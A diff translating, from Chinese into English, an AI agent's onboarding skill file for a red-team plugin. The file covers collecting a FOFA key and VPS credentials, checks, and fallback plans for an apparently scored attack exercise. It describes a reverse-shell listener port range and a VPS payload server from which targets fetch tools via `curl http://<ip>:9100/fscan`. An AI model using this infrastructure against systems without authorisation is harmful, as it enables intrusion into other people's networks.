@@ -1,99 +1,99 @@
 ---
 name: redteam-setup
-description: 首次使用引导：引导提供 FOFA_KEY 与 VPS 登录方式、验证通道可用、给出降级口径（工具链由工具箱附件按需获取）
-whenToUse: 用户第一次使用红队模式时；或 redteam_preflight 报出 onboarding.incomplete / 有技能 broken 时；或用户说"环境没配好""工具装一下"
+description: First-use onboarding: guide the user to provide FOFA_KEY and VPS access, verify the channels work, and state the fallback terms (the toolchain comes from the toolkit attachment on demand)
+whenToUse: The first time the user uses red team mode; or when redteam_preflight reports onboarding.incomplete / some skill is broken; or when the user says "the environment is not set up" or "install the tools"
 role: plan
 enabled: true
 ---
 
-# 首次使用引导（把环境一次配齐）
+# First-use onboarding (set the environment up in one go)
 
-**触发条件**（满足任一即执行本技能，不要跳过）：
-- `redteam_preflight` 返回里 `onboarding.complete=false`；
-- preflight 有 `broken` 技能且原因是"缺环境变量"或"VPS 还是占位符"；
-- 用户第一次进红队模式、或明确说"环境/工具没配好"。
+**Trigger conditions** (run this skill if any one holds; do not skip):
+- `redteam_preflight` returns `onboarding.complete=false`;
+- preflight has a `broken` skill whose reason is "missing environment variable" or "the VPS is still a placeholder";
+- this is the user's first time in red team mode, or the user explicitly says "the environment/tools are not set up".
 
-**核心原则**：**一次性把话说完，一次要齐**。不要挤牙膏式反复找用户要东西——那是这套引导存在的唯一理由。
+**Core principle**: **say everything at once and ask for everything in one go**. Do not drip-feed repeated requests to the user — that is the only reason this onboarding exists.
 
-## 一、先确认你有没有"工具箱"（npm 版默认没有）
+## 1. First confirm whether you have a "toolbox" (the npm version does not by default)
 
-npm 版 `dsh-redteam-mode` **不随包分发工具安装脚本与 9 份攻击链技能**（隧道 / 凭据 /
-WebShell / 反弹 Shell / 横向移动 / 未授权利用）。原因：npm 的发布期自动审查会把
-"包在安装后自动下载渗透二进制"判定为恶意行为特征，整包会被 Blocked。
+The npm version of `dsh-redteam-mode` **does not ship the tool install script or the 9 attack-chain skills** (tunnel / credential /
+WebShell / reverse shell / lateral movement / unauthenticated exploitation). Reason: npm's release-time automated review treats
+"a package that auto-downloads pentest binaries after install" as a malicious-behaviour signature, and the whole package gets Blocked.
 
-- **有** `$DSH_HOME/redteam/setup.sh`（自行取过工具箱、或非 npm 安装）→ 按下面第一、二节走；
-- **没有**（`redteam_preflight` 返回里 `onboarding.setup_script.exists=false`）→ 先去项目
-  GitHub Release 下载 `dsh-redteam-mode-<版本>-toolkit.tar.gz`，解压后按其中 README
-  **由用户自己执行**，再到第三节手动配 `FOFA_KEY` 与 VPS；
-- **都不要**也行：只用本包自带的 14 个侦察/检测向技能（`fofa-recon` / `active-scan` /
-  `nuclei-scan` / `web-fingerprint` / `dir-bruteforce` 等）也能开工，只是拿不到需要落地的成果。
+- If you **have** `$DSH_HOME/redteam/setup.sh` (you fetched the toolkit yourself, or this is a non-npm install) → follow sections 1 and 2 below;
+- If you **don't** (`redteam_preflight` returns `onboarding.setup_script.exists=false`) → first download
+  `dsh-redteam-mode-<version>-toolkit.tar.gz` from the project's GitHub Release, unpack it and follow its README
+  **with the user running it themselves**, then configure `FOFA_KEY` and the VPS manually in section 3;
+- **Neither is fine too**: you can still work using only the 14 recon/detection skills bundled in this package (`fofa-recon` / `active-scan` /
+  `nuclei-scan` / `web-fingerprint` / `dir-bruteforce` etc.), you just won't get results that require a landing.
 
-> **红线**：本插件**不替用户下载或安装任何安全工具**。需要什么，说清获取位置，由用户自己取、自己执行。
+> **Red line**: this plugin **does not download or install any security tool on the user's behalf**. Whatever is needed, state clearly where to get it; the user fetches and runs it themselves.
 
-## 二、要用户提供什么（一次列清，说清"为什么"和"给到哪"）
+## 2. What to ask the user for (list it once, explain "why" and "where it goes")
 
-| 要什么 | 为什么必须 | 给到哪 | 没有会怎样 |
+| What | Why it is required | Where it goes | What happens without it |
 | --- | --- | --- | --- |
-| **FOFA_KEY** | 资产测绘（`fofa-recon`）靠它铺开单位互联网资产面；没有就只能靠 crt.sh + 子域枚举，**边缘资产与未备案资产会大量漏掉** | 环境变量 `FOFA_KEY`，或写进 `$DSH_HOME/.env`（脚本会代写） | 测绘能力降级：找不全资产 → 后面四个阶段都受影响 |
-| **VPS 登录方式**（`user@ip` + 私钥路径） | 反弹 Shell 必须落到**公网可控主机**上；载荷投递、隧道中转也依赖它 | `REDTEAM_VPS_HOST`（`用户@主机`）/ `REDTEAM_VPS_KEY`（私钥路径，默认 `$DSH_HOME/redteam/toolkit/vps/id_rsa`） | 拿不到服务器权限、投递不了载荷、进不了内网 |
-| （可选）测绘平台 key | Quake / Hunter / ZoomEye 与 FOFA 结果差异大，交叉能多找出资产 | 环境变量，按需 | 少一路交叉验证 |
-| （可选）允许 apt 安装 | 补系统工具 | 用户自己执行 `sudo apt install …` | 相关技能降级 |
+| **FOFA_KEY** | Asset mapping (`fofa-recon`) relies on it to spread out the org's internet asset surface; without it you only have crt.sh + subdomain enumeration, and **edge assets and unregistered assets are missed in large numbers** | Environment variable `FOFA_KEY`, or write it into `$DSH_HOME/.env` (the script writes it for you) | Mapping capability degrades: you cannot find all assets → all four later phases are affected |
+| **VPS login** (`user@ip` + private key path) | A reverse shell must land on a **publicly reachable host you control**; payload delivery and tunnel relay depend on it too | `REDTEAM_VPS_HOST` (`user@host`) / `REDTEAM_VPS_KEY` (private key path, default `$DSH_HOME/redteam/toolkit/vps/id_rsa`) | No server access, no payload delivery, no way into the internal network |
+| (optional) mapping platform keys | Quake / Hunter / ZoomEye differ a lot from FOFA; cross-checking finds more assets | Environment variable, on demand | One fewer cross-validation channel |
+| (optional) allowing apt installs | To fill in system tools | The user runs `sudo apt install …` themselves | Related skills degrade |
 
-**话术要求**：列完后**等用户补齐**。不要用"我先用降级方案开工"糊过去——除非用户明确说"就按现有条件打"。
+**Wording requirement**: after listing, **wait for the user to fill in the gaps**. Do not fob them off with "I'll start with the degraded plan" — unless the user explicitly says "go with what you have".
 
-**注意**：用户的 key **不要写进仓库、不要贴进报告、不要在 `redteam_chain_add` 的 `tool` 字段里出现**。
-写进 `$DSH_HOME/.env`（脚本已 `chmod 600`）即可。
+**Note**: the user's key **must not be committed to the repo, pasted into a report, or appear in the `tool` field of `redteam_chain_add`**.
+Writing it into `$DSH_HOME/.env` (the script already does `chmod 600`) is enough.
 
-### FOFA_KEY 怎么拿（要能指导用户）
-1. 登录 <https://fofa.info> → 右上角头像 → **个人中心 → API Key**；
-2. 个人版限额：10,000 次查询/月、1 秒 1 次并发（**脚本与技能都按 1 秒 1 次限速，不要调高**，超了会触发 45012 封禁）；
-3. 拿到后可以自测：`curl -s "https://fofa.info/api/v1/info/my?key=<KEY>"` —— 返回 `"error":false` 即有效。
+### How to get FOFA_KEY (you need to be able to guide the user)
+1. Log in at <https://fofa.info> → avatar in the top right → **Personal Center → API Key**;
+2. Personal plan limits: 10,000 queries/month, 1 concurrent query per second (**the scripts and skills are all rate-limited to 1/sec; do not raise it**, exceeding it triggers a 45012 ban);
+3. Once you have it you can self-test: `curl -s "https://fofa.info/api/v1/info/my?key=<KEY>"` — returning `"error":false` means it is valid.
 
-### VPS 怎么准备（要能指导用户）
-- 一台**公网可达**的 Linux VPS（1 核 1G 够用），安全组放行：`22`（SSH）、`9000-9999`（反弹 Shell 监听段）、`9100`（载荷分发）；
-- 生成/放置 SSH 私钥到 `$DSH_HOME/redteam/toolkit/vps/id_rsa`，权限必须 `chmod 600`；
-- 确认连通：`ssh -i <私钥> <user>@<ip> 'echo ok'`；
-- **载荷分发服务**：VPS 上 `~/payload` 目录 + `python3 -m http.server 9100`（tmux 常驻），
-  目标机可 `curl http://<ip>:9100/fscan` 直接拉工具。
+### How to prepare the VPS (you need to be able to guide the user)
+- A **publicly reachable** Linux VPS (1 vCPU / 1G is enough); open in the security group: `22` (SSH), `9000-9999` (reverse shell listener range), `9100` (payload distribution);
+- Generate/place the SSH private key at `$DSH_HOME/redteam/toolkit/vps/id_rsa`; permissions must be `chmod 600`;
+- Confirm connectivity: `ssh -i <private key> <user>@<ip> 'echo ok'`;
+- **Payload distribution service**: a `~/payload` directory on the VPS + `python3 -m http.server 9100` (kept alive in tmux);
+  the target machine can `curl http://<ip>:9100/fscan` to pull tools directly.
 
-## 三、配置完的验证（必须做完才算引导成功）
+## 3. Verifying the configuration (onboarding only counts as done when this is complete)
 
-逐项实测，**不要只看"文件存在"**：
+Test each item for real; **do not just look at whether "the file exists"**:
 
 ```bash
-# 1) FOFA key 有效
+# 1) the FOFA key is valid
 curl -s "https://fofa.info/api/v1/info/my?key=$FOFA_KEY" | grep -o '"error":[a-z]*'
 
-# 2) VPS 可达（载荷服务是否在跑由工具箱的体检脚本负责）
+# 2) the VPS is reachable (whether the payload service is running is the toolkit healthcheck script's job)
 ssh -i $DSH_HOME/redteam/toolkit/vps/id_rsa -o BatchMode=yes <user>@<ip> 'echo ok'
 
-# 3) 技能注册表可见
-#    用 redteam_preflight 复核，看 available 列表里实际有哪些技能
+# 3) the skill registry is visible
+#    re-check with redteam_preflight and see which skills are actually in the available list
 ```
 
-> 工具二进制与 nuclei 模板库的体检由工具箱里的 `redteam-setup.sh --check` 负责
-> （npm 版不含该脚本，见第一节）。
-## 四、最后一步：写完成标记并复核
+> Health checks for the tool binaries and the nuclei template library are the job of `redteam-setup.sh --check` in the toolkit
+> (the npm version does not include that script, see section 1).
+## 4. Last step: write the completion marker and re-check
 
-配置补齐后，写完成标记（有工具箱脚本时脚本 `--yes` 会自动写；没有就手动写）：
+Once the gaps are filled, write the completion marker (when the toolkit script is present it writes it automatically with `--yes`; otherwise write it by hand):
 
 ```bash
 mkdir -p "$DSH_HOME/redteam" && date -Is > "$DSH_HOME/redteam/.setup-complete"
 ```
 
-然后**再跑一次 `redteam_preflight`**，确认：`onboarding.complete=true`、`broken` 为空或只剩用户明确接受降级的项。
-把最终结论按"能用什么 / 缺什么 / 缺的影响是什么"三条报给用户。
+Then **run `redteam_preflight` again** and confirm: `onboarding.complete=true`, `broken` is empty or contains only items the user explicitly accepted downgrading.
+Report the final conclusion to the user in three items: "what works / what is missing / what the missing part costs".
 
-**改了 `$DSH_HOME/.env` 后必须重启 dsh web**，否则当前进程读不到新的环境变量——
-这一步要明确告诉用户（智能体不能替他重启）。
+**After changing `$DSH_HOME/.env` you must restart dsh web**, otherwise the current process cannot read the new environment variables —
+say this explicitly to the user (the agent cannot restart it for them).
 
-## 五、用户就是不给某些资源时（降级口径）
+## 5. When the user simply won't supply some resources (fallback terms)
 
-| 缺什么 | 降级方案 | 必须向用户说明的限制 |
+| What is missing | Fallback | Limitation you must tell the user |
 | --- | --- | --- |
-| FOFA_KEY | crt.sh 证书透明 + `passive-recon` + `recon-pipeline`（subfinder/ksubdomain/dnsx）+ 搜索引擎与备案信息 | **资产收集不完整**，未备案/边缘资产会漏；得分上限受影响 |
-| VPS | 只做不需要落地的成果（账号权限、数据、未授权访问、WebShell 交付） | **拿不到服务器权限、进不了内网**，`boundary`/`internal`/`central-system` 类得分点基本放弃 |
-| 系统工具（nuclei 等） | 用工具箱里的替代品（httpx/subfinder 仍在） | 漏洞发现能力大幅下降，Nday 检测基本瘫痪 |
-| 全部都没有 | 只做纯被动信息收集与资产梳理 | 明确告诉用户"这次只能做到信息收集阶段" |
+| FOFA_KEY | crt.sh certificate transparency + `passive-recon` + `recon-pipeline` (subfinder/ksubdomain/dnsx) + search engines and registration records | **Asset collection is incomplete**; unregistered/edge assets are missed; the score cap is affected |
+| VPS | only results that need no landing (account privileges, data, unauthenticated access, WebShell delivery) | **No server access, no internal network**; the `boundary`/`internal`/`central-system` scoring points are essentially abandoned |
+| System tools (nuclei etc.) | use the substitutes in the toolkit (httpx/subfinder are still there) | Vulnerability discovery drops sharply; Nday detection is basically dead |
+| None of them | only pure passive recon and asset organizing | Tell the user explicitly "this time we can only get to the recon phase" |
 
-**降级决定要写进汇报**：用户需要知道这次是在什么条件下打的。
+**The fallback decision must go into the report**: the user needs to know under what conditions this engagement was run.
